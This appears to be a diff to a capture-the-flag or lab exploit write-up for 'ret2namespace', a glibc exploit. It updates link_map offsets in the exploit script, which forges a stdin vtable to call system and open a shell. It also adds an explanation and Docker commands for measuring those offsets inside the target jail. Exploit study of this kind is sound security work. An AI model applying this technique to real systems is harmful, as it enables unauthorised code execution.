@@ -296,8 +296,8 @@ RG_IN_LD       = 0x3d000     # _rtld_global in ld
 VDSO_LM_IN_LD  = 0x3e8c0    # vdso link_map in ld
 NS_SIZE        = 0x70        # sizeof(struct link_namespaces)
 DL_NNS_OFF     = 0x700      # 16 * NS_SIZE
-LM_FROM_STDIN  = 0xe980     # libc link_map - stdin
-LM_LNS         = 0xe9b0     # libc_lm->l_ns - stdin
+LM_FROM_STDIN  = 0xe8e0     # libc link_map - stdin
+LM_LNS         = 0xe910     # libc_lm->l_ns - stdin
 FAKE_VT        = 0x200      # fake vtable at stdin + 0x200
 UFLOW_SLOT     = 0x28       # __uflow in _IO_jump_t
 
@@ -338,6 +338,50 @@ time.sleep(0.3)
 p.sendline(b"id")
 print(p.recvline())
 p.interactive()
+```
+
+### Deriving the Offsets
+
+`STDIN_IN_LIBC`, `SYSTEM_OFF` and `RG_IN_LD` come straight from the symbol
+table (`readelf -sW libc.so.6 | grep -E '_IO_2_1_stdin_|\bsystem\b'`,
+`readelf -sW ld-linux-x86-64.so.2 | grep _rtld_global`) — fixed for a given
+glibc build, independent of ASLR. `LD_DRIFT` (`ld_base - stdin_addr`) is
+measured once inside the actual jail via `/proc/<pid>/maps`, the same way as
+in the other PoCs in this repo — it only holds as a constant because nsjail
+fixes the relative spacing between shared libraries there.
+
+`LM_FROM_STDIN` and `LM_LNS` are trickier: libc's `link_map` is heap-allocated
+by the loader at startup, so its position relative to `stdin` depends on the
+exact binary, libc, and loader build — there's no symbol for it. It was
+measured directly by compiling a throwaway debug binary (same source, same
+build flags, `+ -ldl`) that calls `dlopen("libc.so.6", RTLD_NOLOAD)` +
+`dlinfo(RTLD_DI_LINKMAP, ...)` to print the real pointer, run inside the
+jail itself (not locally — same reasoning as `LD_DRIFT`). `LM_LNS - LM_FROM_STDIN
+= 0x30` is `offsetof(link_map, l_ns)`, a fixed quantity for this glibc's ABI,
+confirmed by reading the raw value at that offset and checking it comes back
+as `0` (the default namespace, before any injection).
+
+That probe is checked into `Build/src/probe.c`. It has to be linked against
+the exact same libc/ld as the target, so it's built the same way as
+`ret2namespace.c` itself — inside the build container, with `-ldl` added:
+
+```sh
+docker build -t ret2namespace_probe -f - Build <<'EOF'
+FROM ubuntu:25.04 AS build
+RUN apt-get update && apt-get install -y gcc libc6-dev && rm -rf /var/lib/apt/lists/*
+WORKDIR /build
+COPY src/probe.c .
+COPY src/libc.so.6 /usr/lib/x86_64-linux-gnu/libc.so.6
+COPY src/ld-linux-x86-64.so.2 /usr/lib/x86_64-linux-gnu/ld-linux-x86-64.so.2
+RUN gcc probe.c -o probe -ldl -pie -fPIE \
+    -Wl,-z,relro,-z,now -Wl,-rpath,./ \
+    -Wl,-dynamic-linker,./ld-linux-x86-64.so.2
+EOF
+docker create --name probe_tmp ret2namespace_probe && docker cp probe_tmp:/build/probe . && docker rm probe_tmp
+
+docker cp probe ret2namespace_jail:/srv/app/probe
+docker exec ret2namespace_jail chmod +x /srv/app/probe
+docker exec ret2namespace_jail sh -c 'cd /srv/app && ./probe'
 ```
 
 ---
